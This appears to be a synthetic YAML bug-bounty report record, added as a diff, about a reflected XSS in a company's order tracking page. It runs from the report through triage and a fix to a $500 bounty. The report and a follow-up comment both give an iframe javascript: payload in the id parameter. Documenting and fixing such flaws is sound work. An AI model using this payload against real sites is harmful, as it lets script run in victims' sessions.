@@ -1,0 +1,61 @@
+id: BRM-272
+title: "Reflected XSS in the order tracking page"
+vulnerability_information: |
+  Hello Bramble security,
+
+  Reflected XSS in the order tracking page.
+
+  **Request**
+  ```
+  {{base_url}}/#/track-result?id=<iframe src="javascript:alert(document.domain)">
+  ```
+
+  **Result**
+  The payload executes when the link is opened.
+
+  **Impact**
+  A crafted link runs script in a victim's Bramble session.
+
+  I checked hacktivity and didn't see this one disclosed, so hopefully it's new.
+impact: |
+  A crafted link runs script in a victim's Bramble session.
+timeline:
+  - after: 3h
+    by: team
+    do: state
+    state: needs-more-info
+    message: "Thanks. We couldn't reproduce from the description — could you share the exact request and the response you got?"
+  - after: 2d
+    by: reporter
+    do: comment
+    message: |
+      Sorry about that, here is the exact request:
+
+      ```
+      {{base_url}}/#/track-result?id=<iframe src="javascript:alert(document.domain)">
+      ```
+
+      I ran it again today with a fresh account and it still works.
+  - after: 4h
+    by: team
+    do: comment
+    internal: true
+    message: "Repro'd on prod with test accounts. Valid."
+  - after: 30m
+    by: team
+    do: state
+    state: triaged
+    message: "Reproduced with the new details, thank you. Triaged."
+  - after: 10m
+    by: team
+    do: severity
+    rating: medium
+  - after: 3d
+    by: team
+    do: state
+    state: resolved
+    message: The id is encoded and validated against the order id format.
+  - after: 1d
+    by: team
+    do: bounty
+    amount: 500
